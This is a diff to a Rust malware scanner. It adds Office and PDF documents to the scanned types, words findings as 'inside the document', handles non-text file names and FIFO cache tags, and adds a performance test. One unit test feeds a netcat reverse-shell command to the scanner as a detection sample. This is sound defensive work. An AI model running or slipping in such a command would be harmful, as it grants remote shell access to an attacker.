@@ -16,7 +16,7 @@
 //! a separate action, at `upload_file`.
 
 use std::io::Read;
-use std::path::Path;
+use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::sync::Mutex;
 use std::time::Duration;
@@ -27,7 +27,7 @@ use tokio::time::Instant;
 use walkdir::WalkDir;
 
 use crate::config::Config;
-use crate::content::{self, ContentReport, Unchecked};
+use crate::content::{self, ContentReport};
 use crate::db;
 use crate::state::{Action, Finding, Issue, IssueKind, IssueTarget, Severity};
 
@@ -62,9 +62,24 @@ pub fn hash_file(path: &Path) -> std::io::Result<String> {
 /// A file worth considering, with the facts that validate its cached hash.
 #[derive(Debug, Clone)]
 pub struct Candidate {
+    pub file: PathBuf,
+    /// The same as text, for the window and the database.
     pub path: String,
     pub size: u64,
     pub mtime: i64,
+}
+
+/// Documents whose parts are read like an archive's members, but are not one to the person reading.
+const DOCUMENT_EXTENSIONS: &[&str] = &[
+    "doc", "docm", "docx", "dot", "dotm", "xls", "xlsm", "xlsb", "xlsx", "xlam", "ppt", "pptm", "pptx",
+    "ppam", "pdf", "one", "rtf",
+];
+
+fn is_document(path: &str) -> bool {
+    Path::new(path)
+        .extension()
+        .and_then(|e| e.to_str())
+        .is_some_and(|e| DOCUMENT_EXTENSIONS.contains(&e.to_ascii_lowercase().as_str()))
 }
 
 /// Extensions that can carry something executable, directly or in a wrapper.
@@ -73,6 +88,9 @@ const INTERESTING_EXTENSIONS: &[&str] = &[
     "sh", "bash", "zsh", "run", "appimage", "deb", "rpm", "exe", "msi", "bat", "cmd", "com", "scr",
     "jar", "apk", "dmg", "pkg", "bin", "elf", "so", "dll", "ps1", "vbs", "js", "py", "pl", "rb",
     "php", "desktop", "service", "reg", "hta", "wsf", "jse", "vbe",
+    // documents that can carry macros, scripts or a command
+    "doc", "docm", "docx", "dot", "dotm", "xls", "xlsm", "xlsb", "xlsx", "xlam", "ppt", "pptm", "pptx",
+    "ppam", "pdf", "one", "rtf", "lnk",
     // archives, because what is inside them is usually the point
     "zip", "gz", "tgz", "bz2", "xz", "7z", "rar", "tar", "iso", "img", "cab", "lz", "zst",
 ];
@@ -105,7 +123,12 @@ pub fn is_noise(dir: &Path, skip: &[String]) -> bool {
 }
 
 fn has_cachedir_tag(dir: &Path) -> bool {
-    let Ok(file) = std::fs::File::open(dir.join("CACHEDIR.TAG")) else { return false };
+    let tag = dir.join("CACHEDIR.TAG");
+    // Opening a pipe with that name would wait for a writer for ever.
+    if !std::fs::symlink_metadata(&tag).is_ok_and(|m| m.is_file()) {
+        return false;
+    }
+    let Ok(file) = std::fs::File::open(tag) else { return false };
     let mut head = Vec::with_capacity(CACHEDIR_SIGNATURE.len());
     file.take(CACHEDIR_SIGNATURE.len() as u64).read_to_end(&mut head).is_ok() && head == CACHEDIR_SIGNATURE
 }
@@ -148,6 +171,7 @@ pub fn collect_candidates(paths: &[String], config: &Config) -> Vec<Candidate> {
             }
 
             out.push(Candidate {
+                file: entry.path().to_path_buf(),
                 path: entry.path().to_string_lossy().into_owned(),
                 size: meta.len(),
                 mtime: modified_at(&meta),
@@ -158,7 +182,7 @@ pub fn collect_candidates(paths: &[String], config: &Config) -> Vec<Candidate> {
     // Two configured folders can overlap, /tmp holding a download folder for
     // one, and a file found twice is checked once.
     let mut seen = std::collections::HashSet::new();
-    out.retain(|candidate| seen.insert(candidate.path.clone()));
+    out.retain(|candidate| seen.insert(candidate.file.clone()));
     out.sort_by_key(|candidate| std::cmp::Reverse(candidate.mtime));
     out
 }
@@ -422,7 +446,7 @@ pub fn file_finding(
     } else if let Some(worst) = hits.first() {
         let mut title = worst.title.clone();
         if worst.member.is_some() {
-            title.push_str(", inside the archive");
+            title.push_str(if is_document(path) { ", inside the document" } else { ", inside the archive" });
         }
         let others = hits.iter().filter(|h| h.title != worst.title).count();
         if others > 0 {
@@ -430,14 +454,7 @@ pub fn file_finding(
         }
         (IssueKind::RuleMatch, title)
     } else if !content.unchecked.is_empty() {
-        let title = if content.unchecked.iter().any(|u| matches!(u, Unchecked::Bomb { .. })) {
-            "Possible decompression bomb"
-        } else if content.unchecked.iter().any(|u| matches!(u, Unchecked::Encrypted { .. })) {
-            "Archive protected by a password"
-        } else {
-            "Archive only partly checked"
-        };
-        (IssueKind::UncheckedArchive, title.to_string())
+        (IssueKind::UncheckedArchive, content.unchecked_title().to_string())
     } else {
         (IssueKind::UnknownFile, "File unknown to VirusTotal".to_string())
     };
@@ -608,13 +625,19 @@ pub async fn run_scan(
     let own = crate::indicators::load_rules();
     outcome.notes.extend(own.errors.iter().cloned());
     let indicators = std::sync::Arc::new(crate::indicators::Indicators::load());
+    outcome.notes.extend(indicators.trouble.clone());
     limits.own_rules = own.rules.clone();
     limits.indicators = indicators.clone();
-    let version = if own.version.is_empty() {
-        crate::rules::version().to_string()
-    } else {
-        format!("{}+{}", crate::rules::version(), own.version)
-    };
+    let known = crate::knownhashes::Known::open();
+    limits.known = known.clone();
+    // What was found inside an archive depends on all of these, so a change to
+    // any of them reads the archive again.
+    let version = [crate::rules::version().to_string(), content::READERS.to_string(), own.version.clone(), crate::indicators::fingerprint(), known.version.clone()]
+        .iter()
+        .filter(|part| !part.is_empty())
+        .cloned()
+        .collect::<Vec<_>>()
+        .join("+");
 
     let mut budget = config.vt_budget_per_scan;
 
@@ -633,7 +656,11 @@ pub async fn run_scan(
         });
 
         // 1. The hash, from the cache when the file has not changed.
-        let cached = {
+        // The cache and the buttons go by the name as text, which two such files can share.
+        let odd_name = candidate.file.to_str().is_none();
+        let cached = if odd_name {
+            None
+        } else {
             let conn = db.lock().unwrap();
             db::cached_file(&conn, &candidate.path, candidate.size, candidate.mtime)
         };
@@ -653,12 +680,14 @@ pub async fn run_scan(
                 (entry.sha256, entry.vt_verdict.filter(|_| fresh), stored)
             }
             None => {
-                let path = candidate.path.clone();
-                let hashed = tokio::task::spawn_blocking(move || hash_file(Path::new(&path))).await;
+                let path = candidate.file.clone();
+                let hashed = tokio::task::spawn_blocking(move || hash_file(&path)).await;
                 match hashed {
                     Ok(Ok(hash)) => {
                         let conn = db.lock().unwrap();
-                        let _ = db::put_file(&conn, &candidate.path, &hash, candidate.size, candidate.mtime);
+                        if !odd_name {
+                            let _ = db::put_file(&conn, &candidate.path, &hash, candidate.size, candidate.mtime);
+                        }
                         // Another file with the same contents may already
                         // have an answer worth reusing.
                         let reused = db::verdict_for_hash(&conn, &hash, VERDICT_MAX_AGE);
@@ -687,12 +716,12 @@ pub async fn run_scan(
         let content = match stored_content {
             Some(stored) => stored,
             None if rules_ready => {
-                let path = candidate.path.clone();
+                let path = candidate.file.clone();
                 let limits = limits.clone();
-                let report = tokio::task::spawn_blocking(move || content::inspect(Path::new(&path), &limits))
+                let report = tokio::task::spawn_blocking(move || content::inspect(&path, &limits))
                     .await
                     .unwrap_or_default();
-                if let Ok(json) = serde_json::to_string(&report) {
+                if let (false, Ok(json)) = (odd_name || report.gone, serde_json::to_string(&report)) {
                     let conn = db.lock().unwrap();
                     let _ = db::put_content(&conn, &candidate.path, &version, &json);
                 }
@@ -705,6 +734,9 @@ pub async fn run_scan(
         let mut content = content;
         if let Some(note) = indicators.match_file(&candidate.path, &hash) {
             content.hits.push(crate::rules::indicator_hit(&note));
+        }
+        if let Some(list) = known.lookup(&hash) {
+            content.hits.push(crate::knownhashes::hit(&list));
         }
 
         // 4. The verdict, reused or asked for or postponed.
@@ -765,7 +797,13 @@ pub async fn run_scan(
             }
         }
 
-        if let Some(finding) = file_finding(&candidate.path, &hash, verdict.as_ref(), &content, quarantined) {
+        if let Some(mut finding) = file_finding(&candidate.path, &hash, verdict.as_ref(), &content, quarantined) {
+            if odd_name {
+                finding.issue.actions.retain(|a| a.id == "trust" || a.id == "ignore");
+                if let Some(detail) = &mut finding.issue.detail {
+                    detail.push_str("\n\nIts name is not valid text, so it cannot be moved from here. Rename it and scan again to quarantine it.");
+                }
+            }
             outcome.findings.push(finding);
         }
     }
@@ -811,6 +849,7 @@ fn short_name(path: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::content::Unchecked;
 
     #[test]
     fn a_file_virustotal_never_saw_stays_unknown_in_the_cache() {
@@ -984,6 +1023,17 @@ mod tests {
     }
 
     #[test]
+    fn a_hit_in_a_document_part_is_said_to_be_inside_the_document() {
+        let mut hits = crate::rules::scan_bytes(b"nc -e /bin/sh 10.0.0.1 4444").unwrap();
+        hits[0].member = Some("word/vbaProject.bin".into());
+        let content = ContentReport { hits, ..Default::default() };
+        let document = file_finding("/tmp/Invoice.DOCM", "abc", None, &content, false).unwrap();
+        assert_eq!(document.issue.title, "Reverse shell, inside the document");
+        let archive = file_finding("/tmp/x.zip", "abc", None, &content, false).unwrap();
+        assert_eq!(archive.issue.title, "Reverse shell, inside the archive");
+    }
+
+    #[test]
     fn a_bomb_is_named_as_one() {
         let content = ContentReport {
             unchecked: vec![Unchecked::Bomb { member: "zeros.bin".into(), ratio: 200 }],
@@ -993,6 +1043,17 @@ mod tests {
         assert_eq!(finding.issue.kind, IssueKind::UncheckedArchive);
         assert_eq!(finding.issue.title, "Possible decompression bomb");
         assert_eq!(finding.issue.severity, Severity::Warning);
+    }
+
+    #[test]
+    fn an_archive_with_no_reader_is_said_to_be_closed_and_one_holding_it_partly_checked() {
+        let mut content = ContentReport {
+            unchecked: vec![Unchecked::Unsupported { member: String::new(), format: "RAR".into() }],
+            ..Default::default()
+        };
+        assert_eq!(file_finding("/tmp/x.rar", "abc", None, &content, false).unwrap().issue.title, "Archive not opened");
+        content.members = 2;
+        assert_eq!(file_finding("/tmp/x.zip", "abc", None, &content, false).unwrap().issue.title, "Archive only partly checked");
     }
 
     #[test]
@@ -1183,5 +1244,84 @@ mod tests {
 
         assert_eq!(outcome.files_checked, 0);
         assert!(outcome.notes.iter().any(|n| n.contains("stopped")));
+    }
+
+    /// Half a million files in a home made up to look like one, scanned
+    /// twice: the first time against the budget, the second from the cache.
+    /// Run by hand: GRT_PERF_DIR=<folder on disk> cargo test --release --lib -- --ignored --nocapture half_a_million
+    #[tokio::test]
+    #[ignore]
+    async fn half_a_million_files_stay_within_the_budget() {
+        let root = std::path::PathBuf::from(std::env::var("GRT_PERF_DIR").expect("GRT_PERF_DIR, on a disk rather than in /tmp"));
+        let home = root.join("home");
+        if !root.join("complete").exists() {
+            let _ = std::fs::remove_dir_all(&home);
+            let kinds = ["notes.txt", "photo.jpg", "data.json", "page.html", "song.mp3", "sheet.ods", "cache.bin", "lib.py"];
+            let candidates = ["tool.sh", "setup.exe", "bundle.zip", "report.pdf", "invoice.docm", "run.AppImage"];
+            let areas = [".cache/thumbnails", ".local/share/app", "Documents/work", "Pictures/2026", "Music/albums", "src/project", ".mozilla/firefox/p", "Downloads"];
+            let mut made = 0u32;
+            'outer: for area in areas {
+                for a in 0..25 {
+                    for b in 0..25 {
+                        let dir = home.join(area).join(format!("d{a}")).join(format!("e{b}"));
+                        std::fs::create_dir_all(&dir).unwrap();
+                        for f in 0..100u32 {
+                            let n = made;
+                            let name = if n % 50 == 0 { candidates[(n / 50) as usize % candidates.len()] } else { kinds[n as usize % kinds.len()] };
+                            let body = format!("#!/bin/sh\necho file {n} of a synthetic home, {area}\n").repeat(1 + (n % 7) as usize);
+                            std::fs::write(dir.join(format!("{f}-{name}")), body).unwrap();
+                            made += 1;
+                            if made >= 500_000 {
+                                break 'outer;
+                            }
+                        }
+                    }
+                }
+            }
+            std::fs::write(root.join("complete"), made.to_string()).unwrap();
+        }
+
+        let peak = || {
+            std::fs::read_to_string("/proc/self/status").unwrap_or_default().lines().find(|l| l.starts_with("VmHWM")).map(|l| l.split_whitespace().nth(1).unwrap_or("0").parse::<u64>().unwrap_or(0) / 1024).unwrap_or(0)
+        };
+        let db = Mutex::new(crate::db::open_memory());
+        let config = Config { virustotal_api_key: None, ..Default::default() };
+        let limiter = RateLimiter::new();
+        let cancel = AtomicBool::new(false);
+        let paths = [home.to_string_lossy().into_owned()];
+
+        let started = Instant::now();
+        let first = run_scan(&db, &config, &limiter, &cancel, &paths, &|_| {}).await;
+        let first_time = started.elapsed();
+        let started = Instant::now();
+        let second = run_scan(&db, &config, &limiter, &cancel, &paths, &|_| {}).await;
+        let second_time = started.elapsed();
+        println!(
+            "files on disk: {}, checked: {}, first {:.1} s, second {:.1} s, peak {} MB",
+            std::fs::read_to_string(root.join("complete")).unwrap_or_default(),
+            first.files_checked,
+            first_time.as_secs_f64(),
+            second_time.as_secs_f64(),
+            peak()
+        );
+        assert_eq!(first.files_checked, second.files_checked);
+        assert!(first_time.as_secs() <= PERF_FIRST_SECONDS, "first scan over budget");
+        assert!(second_time.as_secs() <= PERF_SECOND_SECONDS, "second scan over budget");
+        assert!(peak() <= PERF_PEAK_MB, "memory over budget");
+    }
+
+    /// The budget for the half-million-file home: measured on 22 December 2026
+    /// at 36 s, 1.5 s and 133 MB, with room for a slower disk.
+    const PERF_FIRST_SECONDS: u64 = 90;
+    const PERF_SECOND_SECONDS: u64 = 10;
+    const PERF_PEAK_MB: u64 = 300;
+
+    #[cfg(unix)]
+    #[test]
+    fn a_pipe_named_like_the_cache_tag_is_no_tag() {
+        let dir = tempfile::tempdir().unwrap();
+        let name = std::ffi::CString::new(dir.path().join("CACHEDIR.TAG").to_str().unwrap()).unwrap();
+        assert_eq!(unsafe { libc::mkfifo(name.as_ptr(), 0o600) }, 0);
+        assert!(!has_cachedir_tag(dir.path()));
     }
 }
